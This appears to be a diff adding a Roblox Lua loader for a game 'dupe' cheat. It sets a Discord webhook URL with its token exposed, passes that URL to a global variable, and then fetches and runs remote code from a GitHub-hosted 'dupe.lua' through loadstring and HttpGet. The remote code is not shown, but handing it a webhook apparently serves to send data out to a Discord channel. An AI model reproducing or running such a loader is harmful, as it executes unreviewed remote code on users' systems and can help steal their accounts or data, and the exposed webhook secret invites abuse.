@@ -1,0 +1,9 @@
+Webhook = "https://discord.com/api/webhooks/1439834621004222504/IT1fPVnS4kAXA31VUD07OhOY3mSbzXf3PLlBCYaM0O97F0fgLSa5wpuTaeAGjemeJnfb"
+
+if not Webhook:match("discord.com/api/webhooks") then
+end
+
+
+getgenv().UserWebhookURL = Webhook
+
+loadstring(game:HttpGet('https://raw.githubusercontent.com/LXZRz/dupe/refs/heads/main/dupe.lua'))()
